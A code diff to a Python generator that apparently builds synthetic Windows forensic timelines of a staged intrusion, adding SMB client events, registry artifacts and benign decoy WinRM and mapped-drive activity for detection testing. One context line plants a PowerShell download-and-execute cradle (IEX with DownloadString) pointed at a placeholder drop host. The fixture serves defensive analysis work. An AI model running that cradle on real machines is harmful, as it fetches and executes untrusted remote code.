@@ -46,6 +46,7 @@ WINRM = "Microsoft-Windows-WinRM"
 PSH = "Microsoft-Windows-PowerShell"
 EVL = "Microsoft-Windows-Eventlog"
 SYSMON = "Microsoft-Windows-Sysmon"
+SMBC = "Microsoft-Windows-SMBClient"
 
 GUIDS = {
     SEC: "{54849625-5478-4994-a5ba-3e3b0328c30d}", SCM: "{555908d1-a6d7-4695-8e1e-26931d2012f4}",
@@ -53,6 +54,7 @@ GUIDS = {
     CORE: "{1139c61b-b549-4251-8ed3-27250a1edec8}", RDPC: "{28aa95bb-d444-4719-a36f-40462168127e}",
     WINRM: "{a7975c8f-ac13-49f1-87da-5a984a4ab417}", PSH: "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
     EVL: "{fc65ddd8-d6ef-4962-83d5-6e5cfe9ce148}", SYSMON: "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}",
+    SMBC: "{988c59c5-0a1c-45b6-a555-0c62276e327d}",
 }
 CHANNEL_FILE = {
     SEC: "Security.evtx", SCM: "System.evtx", EVL: "Security.evtx",
@@ -63,6 +65,7 @@ CHANNEL_FILE = {
     WINRM: "Microsoft-Windows-WinRM%4Operational.evtx",
     PSH: "Microsoft-Windows-PowerShell%4Operational.evtx",
     SYSMON: "Microsoft-Windows-Sysmon%4Operational.evtx",
+    SMBC: "Microsoft-Windows-SMBClient%4Connectivity.evtx",
 }
 
 # Positional EventData order (as rendered by plaso's "Strings: [...]")
@@ -89,6 +92,8 @@ T = {
     (RDPC, 1024): "Value CustomLevel Name",
     (WINRM, 6): "connection", (WINRM, 91): "resourceUri shellId",
     (PSH, 4104): "MessageNumber MessageTotal ScriptBlockText ScriptBlockId Path",
+    (SMBC, 30807): "Reason ConnectionId SessionId TreeId ShareName ShareNameLength",
+    (SMBC, 30808): "Reason ConnectionId SessionId TreeId ShareName ShareNameLength",
     (SYSMON, 10): "RuleName UtcTime SourceProcessGUID SourceProcessId SourceThreadId SourceImage TargetProcessGUID TargetProcessId TargetImage GrantedAccess CallTrace SourceUser TargetUser",
 }
 MSG = {4624: "An account was successfully logged on.", 4625: "An account failed to log on.", 4648: "A logon was attempted using explicit credentials.", 4672: "Special privileges assigned to new logon.",
@@ -216,6 +221,18 @@ def build(noise_n, seed):
                                              TargetUserName="svc_backup", TargetDomainName=DOM, TargetLogonGuid="{00000000-0000-0000-0000-000000000000}", TargetServerName="FS01", TargetInfo="FS01",
                                              ProcessId="0x1a40", ProcessName="C:\\Users\\svc_backup\\Downloads\\PsExec64.exe", IpAddress=IPS["FS01"], IpPort="445"))
     ws01.art(at(1, 47, 29), kind="reg", key="HKEY_CURRENT_USER\\Software\\Sysinternals\\PsExec", value="EulaAccepted: [REG_DWORD_LE] 1")
+    # routine mapped-drive churn on WS02 (share lost / re-established with a new connection ID each
+    # time, rendered with one leading backslash as newer plaso does): one aggregated finding per day
+    # and type, kept out of the movement graph
+    for i in range(4):
+        ws02.evt(at(0, 10 + i * 9, 0), SMBC, 30807, dict(Reason="3221225987", ConnectionId=str(27489871070597 + i * 977), SessionId="1", TreeId="22",
+                                                        ShareName="\\10.10.1.30\\Public", ShareNameLength="16"))
+        ws02.evt(at(0, 10 + i * 9, 5), SMBC, 30808, dict(Reason="0", ConnectionId=str(27489871070597 + i * 977), SessionId="1", TreeId="22",
+                                                        ShareName="\\10.10.1.30\\Public", ShareNameLength="16"))
+    fs01.art(at(0, 5, 0), kind="reg", hive="OS:C:\\Windows\\System32\\config\\SYSTEM",
+             key="HKEY_LOCAL_MACHINE\\System\\ControlSet001\\Services\\Tcpip\\Parameters\\Interfaces\\{6b1f6c2e-1d2a-4c3b-9e8f-0a1b2c3d4e5f}",
+             value=f"DefaultGateway: [REG_MULTI_SZ] [10.10.1.1]  DefaultGatewayMetric: [REG_MULTI_SZ] [0]  EnableDHCP: [REG_DWORD_LE] 0  IPAddress: [REG_MULTI_SZ] [{IPS['FS01']}]  "
+                   "NameServer: [REG_SZ] 10.10.1.10  SubnetMask: [REG_MULTI_SZ] [255.255.255.0]")
     ws01.art(at(1, 47, 29), kind="prefetch", exe="PSEXEC64.EXE", path="\\USERS\\SVC_BACKUP\\DOWNLOADS\\PSEXEC64.EXE")
     # RDP onwards to WS02
     proc(ws01, at(2, 4, 0), "svc_backup", L, "C:\\Windows\\System32\\mstsc.exe", "mstsc.exe /v:WS02", parent="C:\\Windows\\explorer.exe")
@@ -268,7 +285,9 @@ def build(noise_n, seed):
                                             TicketEncryptionType="0x12", IpAddress="::ffff:" + IPS["WS02"], IpPort="50555", Status="0x0"))
     logon(dc01, at(2, 20, 10), "da_admin", 3, IPS["FS01"], "FS01", D, auth="Kerberos", proc="Kerberos", rid=1110)
     admin(dc01, at(2, 20, 10, 300), "da_admin", D)
-    dc01.evt(at(2, 20, 11), WINRM, 91, dict(resourceUri="http://schemas.microsoft.com/powershell/Microsoft.PowerShell", shellId="{5D2F1C1A-0000-4E4E-9A9A-000000000001}"))
+    dc01.evt(at(2, 20, 11), WINRM, 91, dict(resourceUri=f"http://schemas.microsoft.com/powershell/Microsoft.PowerShell ({DOM}\\da_admin clientIP: {IPS['FS01']})", shellId="{5D2F1C1A-0000-4E4E-9A9A-000000000001}"))
+    # a WinRM shell the server opened to itself (Server Manager style): local, never lateral movement
+    dc01.evt(at(2, 25, 0), WINRM, 91, dict(resourceUri=f"http://schemas.microsoft.com/wbem/wsman/1/windows/shell/cmd ({DOM}\\da_admin clientIP: ::1)", shellId="{5D2F1C1A-0000-4E4E-9A9A-000000000002}"))
     proc(dc01, at(2, 20, 12), "da_admin", D, "C:\\Windows\\System32\\wsmprovhost.exe", "C:\\Windows\\system32\\wsmprovhost.exe -Embedding", parent="C:\\Windows\\System32\\svchost.exe")
     dc01.evt(at(2, 21, 0), PSH, 4104, dict(MessageNumber="1", MessageTotal="1", ScriptBlockText=f"IEX (New-Object Net.WebClient).DownloadString('http://{DROP}/a.ps1'); Get-ADGroupMember 'Domain Admins'",
                                             ScriptBlockId="{8a8b8c8d-0000-0000-0000-000000000001}", Path=""))
@@ -309,7 +328,7 @@ def art_view(host, p):
         msg = f"Prefetch [{p['exe']}] was executed - run count 1 path hints: {p['path']} hash: 0x1A2B3C4D volume: 1 [serial number: 0x5E6F7A8B, device path: \\VOLUME{{01d9a1b2c3d4e5f6-12345678}}]"
         return ("LOG", "WinPrefetch", "prefetch", "windows:prefetch:execution", f"OS:C:\\Windows\\Prefetch\\{p['exe']}-1A2B3C4D.pf", msg, "Last Time Executed", {"executable": p["exe"], "path_hints": [p["path"]], "run_count": 1})
     if k == "reg":
-        return ("REG", "Registry Key", "winreg/winreg_default", "windows:registry:key_value", "OS:C:\\Users\\svc_backup\\NTUSER.DAT", f"[{p['key']}] {p['value']}", "Content Modification Time", {"key_path": p["key"]})
+        return ("REG", "Registry Key", "winreg/winreg_default", "windows:registry:key_value", p.get("hive", "OS:C:\\Users\\svc_backup\\NTUSER.DAT"), f"[{p['key']}] {p['value']}", "Content Modification Time", {"key_path": p["key"]})
     if k == "teamviewer":
         return ("LOG", "TeamViewer connections incoming", "text/teamviewer_connections_incoming", "teamviewer:connections_incoming:entry", "OS:C:\\Program Files\\TeamViewer\\Connections_incoming.txt",
                 p["text"], "Start Time", p["attrs"])
@@ -332,7 +351,11 @@ def write_dynamic(h, path):
         for when, kind, p in h.rows:
             ts = when.isoformat(timespec="microseconds")
             if kind == "evtx":
-                w.writerow([ts, p["desc"], "EVT", "WinEVTX", evtx_message(p), "winevtx", "OS:C:\\Windows\\System32\\winevt\\Logs\\" + CHANNEL_FILE.get(p["prov"], "Application.evtx"), "-"])
+                path = "OS:C:\\Windows\\System32\\winevt\\Logs\\" + CHANNEL_FILE.get(p["prov"], "Application.evtx")
+                w.writerow([ts, p["desc"], "EVT", "WinEVTX", evtx_message(p), "winevtx", path, "-"])
+                if h.name == "FS01":
+                    # plaso 2024+ writes each record once per timestamp (creation and written time)
+                    w.writerow([ts, "Content Modification Time", "EVT", "WinEVTX", evtx_message(p), "winevtx", path, "-"])
             else:
                 s, sl, par, _dt, dn, msg, desc, _a = art_view(h.name, p)
                 w.writerow([ts, desc, s, sl, msg, par, dn, "-"])
